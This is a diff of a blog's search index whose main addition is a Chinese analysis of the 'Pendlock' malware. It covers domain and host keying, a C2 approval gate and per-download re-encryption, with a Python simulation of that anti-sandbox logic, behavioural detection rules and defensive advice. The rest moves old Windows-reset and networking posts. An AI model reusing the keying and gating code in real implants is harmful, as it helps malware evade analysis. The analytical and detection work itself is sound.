+<p>入侵入口被怀疑是内网的 AhsayCBS 备份服务器，对应 CVE-2026-105133 与 CVE-2026-105134。厂商热修发布于 10 月 12 日，恰好在首次投递前一天，不过报告也说明这只是时间窗口吻合，没有直接证据。</p>
+<p>这套样本对抗沙箱和哈希情报的思路比较明确：严格控制载荷的解密与下发条件，离开目标环境就直接退出。</p>
+<h2 id="四层过滤机制"><a class="anchor" href="#四层过滤机制">#</a> 四层过滤机制</h2>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797969979371-z1q22-pendlock-layers.png?v=2" alt="Pendlock 四层过滤示意" /></p>
+<p><strong>第一层，loader 绑域。</strong> 第三版 loader 会读取本机的 AD DNS 域名，计算 SHA-256 后和内置哈希比对；对不上就静默返回，宿主进程照常运行，既不报错也不崩溃。匹配后，再用「域名 + 载荷头部盐」的 SHA-256 切出 AES-128-CBC 的 key 和 IV。因为域名没有明文写在 loader 里，样本副本脱离目标内网就无法解密。代价是攻击者在构建前必须已经拿到目标的内部域名。</p>
+<p><strong>第二层，C2 审批等待。</strong> stager 把主机指纹（计算机名、AD 域、PID、宿主进程名，英国版还加了 MAC）用 AES-256-GCM 加密后放进  <code>d</code>  字段， <code>fp</code>  实际是 build ID（AES key 的 SHA-256 前 16 位 hex）。C2 只有四种响应： <code>pending</code> （≤256 字节，睡眠 14.6~25.4 秒后再询问，实现为  <code>14600 + rand() % 10801</code>  毫秒）、 <code>denied</code> （直接退出）、大于 256 字节（视为加密载荷），以及其他内容（重试，连续失败三次后重新解析域名）。沙箱运行时通常只会停在反复  <code>pending</code>  或  <code>denied</code> 。</p>
+<p><strong>第三层，植入体绑单机。</strong> 配置块长 1024 字节，使用 AES-128-ECB 加密，key 拆成  <code>CONFIG_KEY_PART_0</code> ~ <code>3</code>  四个 dword 存放在  <code>.text</code>  段里，解密后开头是  <code>DE C0 AD DE BE EF CA FE</code> 。偏移  <code>0x23C</code>  是 keying 模式（0 关闭、1 计算机名、2 首块网卡 MAC 小写 12 位 hex、3 DNS 域）， <code>0x240</code>  存 32 字节 SHA-256 期望值。不匹配会在任何规避或网络代码执行前直接调用  <code>ExitProcess(0)</code> 。v2.5.3 相比 v2.5.2，在 1,243 个函数里有 1,240 个完全相同，只新增了两个函数并改动一处启动调用，可见加锁改动很小。</p>
+<p><strong>第四层，每次下载重加密。</strong> Bitdefender 间隔半小时从活 C2 取了两次载荷，两份文件除加密配置块及解开它的 key 外完全一致。C2 每次下发都会现生成随机 key 重封装配置，导致同一主机两次拿到的文件哈希也不同，基于哈希的情报共享也就失效了。</p>
+<div class="note warning">
+<p>第四层算不上真正的锁。key 会随文件一起下发，拿到文件就能解开配置，所以它主要干扰的是把同一个哈希复用给下一位受害者。真正让副本在其他机器上跑不起来的是第一层和第三层。</p>
+</div>
+<h2 id="在-linux-上模拟四层逻辑"><a class="anchor" href="#在-linux-上模拟四层逻辑">#</a> 在 Linux 上模拟四层逻辑</h2>
+<p>公开报告把协议和字段都写清楚了，下面用一段 160 行的 Python 脚本在 Linux 上模拟核心判定逻辑。脚本不联网，也不接触真实样本，只分成三段： <code>loader_build/loader_open</code>  负责域校验， <code>seal_config/implant_run</code>  负责主机名绑定， <code>C2.poll</code>  负责等待与重加密。</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">loader_open</span>(<span class="params">blob: bytes, domain: str</span>) -&gt; bytes | <span class="keyword">None</span>:</span></span><br><span class="line">    salt, want, ct = blob[:<span class="number">16</span>], blob[<span class="number">16</span>:<span class="number">48</span>], blob[<span class="number">48</span>:]</span><br><span class="line">    <span class="keyword">if</span> sha256(domain.encode()) != want:      <span class="comment"># 不匹配就安静返回</span></span><br><span class="line">        <span class="keyword">return</span> <span class="literal">None</span></span><br><span class="line">    kh = sha256(domain.encode() + salt)</span><br><span class="line">    dec = Cipher(algorithms.AES(kh[:<span class="number">16</span>]), modes.CBC(kh[<span class="number">16</span>:<span class="number">32</span>])).decryptor()</span><br><span class="line">    pt = dec.update(ct) + dec.finalize()</span><br><span class="line">    <span class="keyword">return</span> pt[:-pt[<span class="number">-1</span>]]</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">implant_run</span>(<span class="params">pkg: dict</span>) -&gt; int:</span></span><br><span class="line">    key = bytes.fromhex(pkg[<span class="string">&quot;key&quot;</span>])</span><br><span class="line">    dec = Cipher(algorithms.AES(key), modes.ECB()).decryptor()</span><br><span class="line">    raw = dec.update(bytes.fromhex(pkg[<span class="string">&quot;cfg_ct&quot;</span>])) + dec.finalize()</span><br><span class="line">    cfg = json.loads(raw.rstrip(<span class="string">b&quot;\x00&quot;</span>))</span><br><span class="line">    mode = cfg[<span class="string">&quot;keying_mode&quot;</span>]                     <span class="comment"># 1=主机名 2=MAC 3=域</span></span><br><span class="line">    got = sha256(host_value(mode)).hex()</span><br><span class="line">    <span class="keyword">if</span> <span class="keyword">not</span> hmac.compare_digest(got, cfg[<span class="string">&quot;sealed&quot;</span>]):</span><br><span class="line">        <span class="keyword">return</span> <span class="number">3</span>                                  <span class="comment"># 对应 ExitProcess(0) 之前退出</span></span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span></span><br></pre></td></tr></table></figure>
+<p>等待分支按报告里的时序实现： <code>pending</code>  时睡眠  <code>14.6 + rand(0,10.8)</code>  秒， <code>denied</code>  直接退出，批准后每次生成新的 32 字节 AES-GCM key 重新封装。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock1</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py lock2</span><br><span class="line">HOST_OVERRIDE=WS-0421 python3 pendlock_lab.py gate</span><br></pre></td></tr></table></figure>
+<p>在 Linux 上的原始输出如下：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[lock1] blob=640B  sha256=9b64e5081888119c</span><br><span class="line">[lock1] open in  corp.example.internal: OK</span><br><span class="line">[lock1] open in  lab.local: None (静默退出)</span><br><span class="line">[lock2] host=WS-0421 本机跑 -&gt; exit=0</span><br><span class="line">[lock2] 复制到 OTHER-PC -&gt; exit=3</span><br><span class="line">[lock2] mode2(MAC) exit=0  mode3(domain) exit=0</span><br><span class="line">[lock2] mode3 换域 wrong.local -&gt; exit=3</span><br><span class="line">[gate] sandbox init -&gt; &#123;&quot;status&quot;: &quot;pending&quot;&#125;</span><br><span class="line">[gate] sandbox poll #1 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (23.5s)</span><br><span class="line">[gate] sandbox poll #2 -&gt; b&#x27;&#123;&quot;status&quot;: &quot;pending&quot;&#125;&#x27; (38.4s)</span><br><span class="line">[gate] approved payload1=2179B sha256=ccdbc5f9efa1a64a</span><br><span class="line">[gate] approved payload2=2179B sha256=d4ea203d278e9907</span><br><span class="line">[gate] same-hash? False</span><br><span class="line">[gate] payload1/payload2 内层配置相同? True  外层 key 不同? True</span><br><span class="line">[gate] payload1 本机跑 exit=0  payload2 本机跑 exit=0</span><br><span class="line">[gate] payload1 拷到 OTHER-PC exit=3</span><br></pre></td></tr></table></figure>
+<p>沙箱两次轮询实际耗了 23.5 秒和 38.4 秒（每轮随机 14.6~25.4 秒，外加脚本开销）。同一主机两次下载的哈希分别为  <code>ccdbc5f9…</code>  和  <code>d4ea203d…</code> ，内层配置字节完全相同，只是外层 key 变了；两份在原主机运行都返回 0，拷到  <code>OTHER-PC</code>  都返回 3。从编写到跑完耗时不到 10 分钟，这套校验和重加密本身实现起来并不复杂，真正有门槛的是前期获取目标内部域名以及初始投递。</p>
+<h2 id="复现和排查时容易弄错的地方"><a class="anchor" href="#复现和排查时容易弄错的地方">#</a> 复现和排查时容易弄错的地方</h2>
+<ol>
+<li><strong>哈希大小写。</strong> Windows 的  <code>GetComputerNameW</code>  返回的计算机名通常为大写。脚本初版直接取  <code>socket.gethostname()</code>  的小写值去比对，同一台机器也返回了  <code>exit=3</code> 。分析样本复算 keying 哈希对不上时，可以先检查大小写和字符编码，再确认 keying 模式。</li>
+<li><strong>判载荷看长度，不看内容。</strong> 按报告描述，只有 HTTP 200 且响应 ≤256 字节时才会检查里面是不是  <code>pending</code> / <code>denied</code> ；超过 256 字节就直接视为载荷。如果反过来按 JSON 能否解析来分流，遇到畸形载荷就会判错分支。</li>
+<li><strong> <code>pending</code>  的阈值和重试。</strong>  <code>14600 + rand() % 10801</code>  毫秒意味着 15~25 秒轮询一次，连续失败三次会丢弃缓存的 C2 地址并重新解析域名。沙箱若只观察 60 秒就认定没有外联，会漏掉后面的轮询。</li>
+<li><strong>重加密不影响同机运行。</strong> 上面的输出专门打印了  <code>内层配置相同? True</code> ：同主机两份载荷都能运行，说明重加密只改变文件哈希。单凭「每次哈希不同」判断副本失效容易误读。</li>
+<li><strong>反射加载后的头部擦除。</strong> stager 映射 DLL 后会抹掉 PE 头，内存扫描按 MZ/PE 特征找模块容易漏报，报告更建议关注进程行为。</li>
+</ol>
+<h2 id="基于行为的检测规则"><a class="anchor" href="#基于行为的检测规则">#</a> 基于行为的检测规则</h2>
+<p>报告里提到攻击者可以更换每个副本的哈希，却很难省掉创建宿主进程和发起外联这两个动作。按这个思路写了个小脚本  <code>hunt_pendlock.py</code> ，用六条行为规则扫描 JSONL 事件流，测试集包含 10 条合成事件（4 条正常、6 条恶意）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[S1] 2026-10-13T11:57:02Z host=srv-bak01 服务安装指向 Users\Public 下的 cmd 启动</span><br><span class="line">[S6] 2026-10-13T11:57:02Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line">[S2] 2026-10-13T11:57:04Z host=srv-bak01 msiexec 以挂起且无 /i /x 参数启动（sacrificial process）</span><br><span class="line">[S4] 2026-10-13T11:57:05Z host=srv-bak01 服务器直接向 1.1.1.1 / 8.8.8.8 发 53 端口 DNS</span><br><span class="line">[S5] 2026-10-13T11:57:06Z host=srv-bak01 SDK 伪装 UA 打 /api/v2/sdk/init</span><br><span class="line">[S3] 2026-10-13T12:20:44Z host=srv-ita02 wsmprovhost 不带 -Embedding 启动</span><br><span class="line">[S6] 2026-10-13T12:21:10Z host=srv-bak01 服务安装 10 秒内即被删除且指向 Public 目录批处理</span><br><span class="line"></span><br><span class="line">scanned=10 hits=7</span><br></pre></td></tr></table></figure>
+<p>4 条正常事件（ <code>svchost.exe -k netsvcs</code>  服务、 <code>explorer.exe</code>  启动、内网 DNS、普通浏览器 UA）零命中，6 条恶意事件命中 7 次（S1 和 S6 同时触发了同一条服务安装）。这些规则不依赖文件哈希、域名或完整 UA 值，更换 build 或 CloudFront 域名后依然生效。</p>
+<div class="note info">
+<p>六条规则对应的事件源：Sysmon EID 1（进程创建，关注  <code>suspended</code>  与命令行中是否缺少  <code>/i</code> 、 <code>-Embedding</code> ）、EID 13 注册表（服务项）、Windows System 日志 7045（服务安装，结合 10 秒内删除的时间窗）、Sysmon EID 22（DNS 查询，留意服务器直连  <code>1.1.1.1</code> / <code>8.8.8.8</code> ）、TLS 代理日志（ <code>WorkspaceCloud-SDK/4.2.1</code> 、 <code>/api/v2/sdk/init</code> ）。</p>
+</div>
+<h2 id="防守排查建议"><a class="anchor" href="#防守排查建议">#</a> 防守排查建议</h2>
+<p>按投入产出比整理报告里的防御建议：</p>
+<ol>
+<li><strong>关注异常宿主进程行为。</strong> 新建的系统进程处于挂起状态且缺少常规参数（ <code>msiexec</code>  无  <code>/i</code>  或  <code>/x</code> 、 <code>wsmprovhost</code>  无  <code>-Embedding</code> ），紧接着发起外联。英国版用的是  <code>msiexec.exe</code> ，意大利版用的是  <code>wsmprovhost.exe</code> 。排查时需先梳理软件分发工具的基线，避免把正常安装混进来。</li>
+<li><strong>短命服务与 Public 目录批处理。</strong>  <code>gethostsystem</code>  这类提权通常在几秒内创建服务、执行  <code>C:\Users\Public</code>  下的  <code>.bat</code> ，随后删掉服务。7045 事件里出现  <code>ImagePath</code>  指向  <code>cmd.exe</code>  加 Public 目录批处理时可以直接告警。</li>
+<li><strong>收口服务器出站 DNS。</strong> stager 的域名解析顺序为缓存、直连  <code>1.1.1.1</code> / <code>8.8.8.8</code>  的 UDP 53、DoH、系统解析器。把服务器出站 DNS 强制收敛到内网解析器，可以更容易留下查询记录。</li>
+<li><strong>留存内存和全流量。</strong> 已知样本共用一个静态 PSK（Bitdefender 未公开具体值），内层 AES-GCM key 由 HKDF-SHA256 从 PSK 派生，salt 为  <code>c2-framework-psk-salt-v1</code> ，info 为  <code>c2-encryption-key</code> 。如果外层 TLS 可解，内层理论上具备离线解密的条件，更适合作为事后取证手段。</li>
+<li><strong>收紧备份服务器的补丁与监控。</strong> 英国事件中的命令就源于备份服务器。此类机器通常存有较高权限的凭据，管理口应当放进管理员网段。</li>
+<li><strong>IOC 用来回溯历史日志。</strong> 公开 IOC 位于 Bitdefender 的  <code>malware-ioc</code>  仓库  <code>2026_12-pendlock-iocs.csv</code> ，含哈希与 build ID。考虑到每个副本哈希都可能变化，它更适合用于历史日志排查，直接拿来做实时拦截效果有限。</li>
+</ol>
+<div class="note success">
+<p>关键参数汇总：loader 18,944 字节、unknown.ico 154 KB、stager 约 200 KB、implant 515 KB / 40 条命令、3 个 loader 版本 / 9 天、pending 间隔 14.6~25.4 秒、载荷阈值 256 字节、配置块 1,024 字节、keying 模式 4 种、HKDF 输出 32 字节 AES-256-GCM key。行为规则 6 条，10 条合成事件命中 7 次、4 条正常事件零误报。</p>
+</div>
+]]></content>
+      <categories>
+        <category>安全研究</category>
+      </categories>
+      <tags>
+        <tag>恶意代码分析</tag>
+        <tag>Pendlock</tag>
+        <tag>免杀对抗</tag>
+        <tag>环境密钥</tag>
       </tags>
   </entry>
   <entry>
@@ -4223,25 +4223,6 @@
       </tags>
   </entry>
   <entry>
-    <title>win10系统重置教程(可进入系统)</title>
-    <url>/2022/01/26/win10%E7%B3%BB%E7%BB%9F%E9%87%8D%E7%BD%AE%E6%95%99%E7%A8%8B-%E5%8F%AF%E8%BF%9B%E5%85%A5%E7%B3%BB%E7%BB%9F/</url>
-    <content><![CDATA[<p><strong>键盘按 WIN+I 打开 WIn10/11 的系统设置；</strong></p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201262122194.png" alt="" /></p>
-<p>这边以 WIn11 设置为例，不影响教程；</p>
-<p><img data-src="https://image.wawacm.com/wawacdn/202201262124833.png" alt="" /></p>
-<p><strong>左上角搜索栏搜索 “重置”，并点击重置此电脑；</strong></p>
-<p>然后点重置此电脑 / 初始化，即可。</p>
-<p>建议选择保留文件重置，否则您的电脑文件会消失哦！</p>
-<p>但重要文件还是建议备份一下的！</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>重置</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>Use-After-Rebirth 漏洞原理与 Debian 13 的修复状态检测</title>
     <url>/2026/12/23/use-after-rebirth-cve-2026-143204-143466-socket-uapi-probe/</url>
     <content><![CDATA[<h2 id="被移除的两条-socket-状态转换"><a class="anchor" href="#被移除的两条-socket-状态转换">#</a> 被移除的两条 socket 状态转换</h2>
@@ -4374,6 +4355,25 @@
       </tags>
   </entry>
   <entry>
+    <title>win10系统重置教程(可进入系统)</title>
+    <url>/2022/01/26/win10%E7%B3%BB%E7%BB%9F%E9%87%8D%E7%BD%AE%E6%95%99%E7%A8%8B-%E5%8F%AF%E8%BF%9B%E5%85%A5%E7%B3%BB%E7%BB%9F/</url>
+    <content><![CDATA[<p><strong>键盘按 WIN+I 打开 WIn10/11 的系统设置；</strong></p>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201262122194.png" alt="" /></p>
+<p>这边以 WIn11 设置为例，不影响教程；</p>
+<p><img data-src="https://image.wawacm.com/wawacdn/202201262124833.png" alt="" /></p>
+<p><strong>左上角搜索栏搜索 “重置”，并点击重置此电脑；</strong></p>
+<p>然后点重置此电脑 / 初始化，即可。</p>
+<p>建议选择保留文件重置，否则您的电脑文件会消失哦！</p>
+<p>但重要文件还是建议备份一下的！</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>重置</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>修复系统</title>
     <url>/2022/01/27/%E4%BF%AE%E5%A4%8D%E7%B3%BB%E7%BB%9F/</url>
     <content><![CDATA[<h1 id="一般电脑修复"><a class="anchor" href="#一般电脑修复">#</a> 一般电脑修复</h1>
@@ -4413,6 +4413,35 @@
       <tags>
         <tag>系统</tag>
       </tags>
+  </entry>
+  <entry>
+    <title>公告-2022/1/27</title>
+    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
+    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
+<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
+<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
+<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
+<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
+<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
+<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
+<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
+<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
+<p>娃娃团队官方博客：</p>
+<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
+<p><a href="http://blog.wxl.pw/">境外线路</a></p>
+<p>官网:</p>
+<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
+<p>其他网站无影响；</p>
+<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
+<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
+<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
+<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
+<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
+<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
+]]></content>
   </entry>
   <entry>
     <title>wolfSSL 5.9.2 到 5.9.6 的 X509_verify_cert 候选重试行为差异</title>
@@ -4627,35 +4656,6 @@
       </tags>
   </entry>
   <entry>
-    <title>公告-2022/1/27</title>
-    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
-    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
-<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
-<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
-<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
-<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
-<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
-<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
-<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
-<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
-<p>娃娃团队官方博客：</p>
-<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
-<p><a href="http://blog.wxl.pw/">境外线路</a></p>
-<p>官网:</p>
-<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
-<p>其他网站无影响；</p>
-<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
-<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
-<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
-<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
-<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
-<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
-]]></content>
-  </entry>
-  <entry>
     <title>最强卸载工具 IObit Uninstaller 特别版</title>
     <url>/2023/02/08/%E6%9C%80%E5%BC%BA%E5%8D%B8%E8%BD%BD%E5%B7%A5%E5%85%B7IObitUninstaller%E7%89%B9%E5%88%AB%E7%89%88/</url>
     <content><![CDATA[<p><img data-src="https://image.wawacm.com/wawacdn/20221026111188788878.png" alt="" /></p>
@@ -4749,99 +4749,6 @@
       </categories>
       <tags>
         <tag>网络</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>电脑重装系统教程</title>
-    <url>/2020/10/10/%E7%94%B5%E8%84%91%E9%87%8D%E8%A3%85%E7%B3%BB%E7%BB%9F%E6%95%99%E7%A8%8B/</url>
-    <content><![CDATA[<p>重装的前提：</p>
-<p><strong>1. 有一台可用的电脑</strong></p>
-<p><strong>2. 有一个 8G 以上的 U 盘</strong></p>
-<p>重装系统分如下几步：</p>
-<p><strong>1. 下载安装 PE</strong></p>
-<p><strong>2. 下载系统复制到 U 盘</strong></p>
-<p><strong>3. 进入 PE</strong></p>
-<p><strong>4. 分区（可选）</strong></p>
-<p><strong>5. 重装系统</strong></p>
-<p><strong>1. 下载安装 PE</strong></p>
-<p>我们这边使用的 PE 软件是大白菜，百度搜索大白菜 PE 重装，并且下载安装到电脑上</p>
-<p>将您的 U 盘插入电脑</p>
-<p>开始制作 PE</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U72a8d5a1cbea4f0981939463b08cf7f0x.jpg" alt="img" /></p>
-<p><strong>2. 下载系统复制到 U 盘</strong></p>
-<p><img data-src="https://ae01.alicdn.com/kf/U51bf6001ee644becb1f4a900cb122f5by.jpg" alt="img" /></p>
-<p>打开百度，搜索：“MSDN 我告诉你”，进到 MSDN 我告诉你官网，选择左边的操作系统，选择您想要重装的操作系统，这边以 WIN10 为例</p>
-<p>选中对应的操作系统后，选择对应的版本，点右边的详细信息，复制下面的 ea2k 链接到迅雷下载，下载完成后，把系统复制到 U 盘即可。</p>
-<p><strong>3. 进入 PE</strong></p>
-<p>将 U 盘插入需要重装的电脑上</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U1ab1aa4c43474493a4afead945802e40E.jpg" alt="img" /></p>
-<p>根据对应的电脑型号，选择对应的按键；</p>
-<p>例如我的电脑是联想笔记本，我就选择按 F12</p>
-<p>开机连续按 F12，进到这个画面</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U0e074de2d6d64ff5a91581d1be573883M.jpg" alt="img" /></p>
-<p>选择对应的 U 盘，回车即可，（若您无法进入到快捷热键启动界面，请百度您的主板型号 + 怎么设置 U 盘第一启动项）</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U2e6dd56589ba45838f20bed6652485f8k.jpg" alt="img" /></p>
-<p>默认情况下选择 WIN8PE 回车</p>
-<p>（若无法进入 WIN8PE，请选择兼容 PE）</p>
-<p><strong>4. 分区（可选）</strong></p>
-<p><strong>这一步是可选操作，若您不想分区，直接跳到第 5 步操作</strong></p>
-<p>进入到 PE 后，我们选择桌面的分区工具</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Uef173960936b4c6e8a15ecc948520e073.jpg" alt="img" /></p>
-<p>打开分区工具后，我们选择对应的硬盘，并且单击上方的快速分区</p>
-<p><img data-src="https://ae01.alicdn.com/kf/Uf626b260451040e8b8a3af0ef8bc5ab0Z.jpg" alt="img" /></p>
-<p><img data-src="https://ae01.alicdn.com/kf/Ua7e8623405534b3bb276ff0c341d03acc.jpg" alt="img" /></p>
-<p><img data-src="https://ae01.alicdn.com/kf/U38d056847f574c48bed962629f1a931cu.jpg" alt="img" /></p>
-<p>这样就分区完成啦</p>
-<p>分区完成后建议重启，重新进入 PE</p>
-<p><strong>5. 重装系统</strong></p>
-<p>默认情况下进 PE 后会弹出大白菜 PE 装机工具，若没有弹出，请在桌面打开此工具</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U3830beac33a84193a5c4d73a338d29b0a.jpg" alt="img" /></p>
-<p>选择浏览，找到刚才复制到 U 盘的系统文件</p>
-<p>选中 C 盘</p>
-<p>单击确定</p>
-<p><img data-src="https://ae01.alicdn.com/kf/U3c75f5853aff4dbd83e6f3d23cb8b304U.jpg" alt="img" /></p>
-<p>请务必确认增加引导和格式化分区已勾选了</p>
-<p>请一定要打勾</p>
-<p>然后点确定即可</p>
-<p>---------------------------------------------------------------</p>
-<p>到此重装就完成啦！！</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>重装</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>科普VPS的线路：163、CN2、GTT、Telia等线路知识</title>
-    <url>/2020/10/11/%E7%A7%91%E6%99%AEVPS%E7%9A%84%E7%BA%BF%E8%B7%AF%EF%BC%9A163%E3%80%81CN2%E3%80%81GTT%E3%80%81Telia%E7%AD%89%E7%BA%BF%E8%B7%AF%E7%9F%A5%E8%AF%86/</url>
-    <content><![CDATA[<h2 id="163骨干网"><a class="anchor" href="#163骨干网">#</a> 163 骨干网</h2>
-<p>163 骨干网也就是我们通常说的 AS4134 接入的带宽，是中国电信的骨干网，也就是我们经常看到 202.97 开头的路由，此网络负责了 90% 的电信业务负载（163 有电信整个海外出口的 90% 带宽容量）。<br />
-目前直接和 163 有 Peer 比如饭桶、QN、CERA 等机房，最近全 163 路由的机房都表现得不理想，其实并不是机房的问题，而是目前 163 回国方向非常拥堵（godaddy 啥的超大规模流量往国内攻击）导致大家都很不开心。但是也有机房采用 163 IN 的方向，OUT 使用其他运营商来解决，稍后说到。</p>
-<h2 id="美洲电信as36678"><a class="anchor" href="#美洲电信as36678">#</a> 美洲电信 AS36678</h2>
-<p>这是中国电信美洲分公司自己的 ASN 号码，实际上就比 4134 多了一跳，质量上和 4134 是一个级别（当然也不排除 36678 和 4134 的链路被打满就傻逼了）。 36678 的优点是接入灵活也有 Telia 接入能够解决美国本土一些的访问需求。36678 用美洲分公司直接运营，不需要经过电信集团公司审批，适合快速业务上线需求。</p>
-<h2 id="电信cn2-gt"><a class="anchor" href="#电信cn2-gt">#</a> 电信 CN2 GT</h2>
-<p>CN2 GT 是电信 CN2 产品线中的 global transit 的产品，CN2 GT 到中国国际出口拥有自己的单独线路，但是进入国内的还是使用的 163 出口。<br />
-接入 CN2 GT 的机房也比较多，例如 C3、ENZU、esited 等等，所以这也是最近为什么 C3 这些机房都出现了回国堵死的情况，因为实际上 CN2 GT 共享上的是 163 的出口，CN2 GT 并没有自己的中国出口。 这也是为什么 CN2 GT 会走到很多 202 的 163 骨干上去就是这个原因。</p>
-<h2 id="中国电信-cn2-gia"><a class="anchor" href="#中国电信-cn2-gia">#</a> 中国电信 CN2 GIA</h2>
-<p>这是电信号称的明星产品，和 CN2 GT 最大的区别在于，CN2 GIA 拥有独立的回国链路，属于轻度负载以保证访问品质。 这种带宽的质量应当是电信网络最好的，但是缺点也比较明显。 缺点一，整个 GIA 的出口带宽较小，容易在较大流量攻击的时候导致整个 GIA 网络波动，和攻击的随机性比较强一样，指不定什么时候抽一抽。 缺点二、价格相对较贵，价格是 CN2 GT 的 3 倍左右的售价。<br />
-当然对有些要求高又多金的客户来说，这肯定是不二的选择。</p>
